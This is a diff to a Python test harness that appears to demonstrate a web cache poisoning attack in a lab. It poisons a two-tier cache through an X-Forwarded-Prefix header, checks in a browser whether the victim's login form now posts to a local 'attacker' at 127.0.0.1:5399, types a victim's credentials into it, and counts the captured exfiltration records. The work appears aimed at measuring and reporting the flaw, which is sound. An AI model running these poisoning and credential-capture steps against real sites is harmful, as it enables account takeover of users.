@@ -371,7 +371,7 @@ def http_login(user, password, base=API):
     cj = http.cookiejar.CookieJar()
     op = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
     try:
-        _, page, _ = http_get(base + "/Account/Login", timeout=10)
+        page = op.open(base + "/Account/Login", timeout=10).read().decode("utf-8", "replace")
         m = re.search(r'name="__RequestVerificationToken"[^>]*value="([^"]+)"', page)
         if not m:
             return None, "no-token"
@@ -536,7 +536,11 @@ def variant_browser_arm(edge, variant, insecure=False, user="victim"):
         out["form_action_prop"] = js(driver, "return document.getElementById('loginForm').action")
         out["login_page_script_src_prop"] = js(
             driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
-        form_to_attacker = "127.0.0.1:5399" in (out.get("form_action_prop") or "")
+        try:
+            pu = urllib.parse.urlsplit(out.get("form_action_prop") or "")
+            form_to_attacker = (pu.hostname == "127.0.0.1" and pu.port == 5399)
+        except Exception:
+            form_to_attacker = False
         out["form_resolved_to_attacker"] = form_to_attacker
         if form_to_attacker:
             driver.find_element(By.ID, "username").send_keys(user)
@@ -644,6 +648,7 @@ def phase_carrier():
     origin_poison = cache_fetch(ORIGIN_CACHE + "/", {"X-Forwarded-Prefix": VARIANTS[0]["raw"]})
     origin_victim = cache_fetch(ORIGIN_CACHE + "/")
     log_json("CARRIER_ORIGIN_TIER", {"poison": origin_poison, "victim": origin_victim})
+    log("CACHE_NO_VARY", "yes" if victim.get("vary") is None else "no")
     log("CACHE_TWO_TIER_POISON", "yes" if poison.get("cache") == "MISS" and victim.get("cache") == "HIT"
         and victim.get("hostile") and origin_victim.get("hostile") else "no")
     # multi-key poison: the attacker is not limited to one URL; a targeted purge must cover all.
@@ -1121,7 +1126,10 @@ def phase_post_purge():
 def phase_scale():
     log("PHASE", "scale")
     summary = attacker_summary()
-    exfils = summary.get("exfils") or []
+    all_exfils = summary.get("exfils") or []
+    # fleet-only: the anonymous variant-arm exfils are not part of the one-poison fleet window
+    exfils = [e for e in all_exfils
+              if (e.get("payload") or {}).get("atoUser") in PRINCIPALS]
     tss = [e.get("t") for e in exfils if e.get("t")]
     window = round(max(tss) - min(tss), 3) if len(tss) > 1 else 0.0
     # measured constants (labelled): one attacker request poisoned the carrier; the fleet of
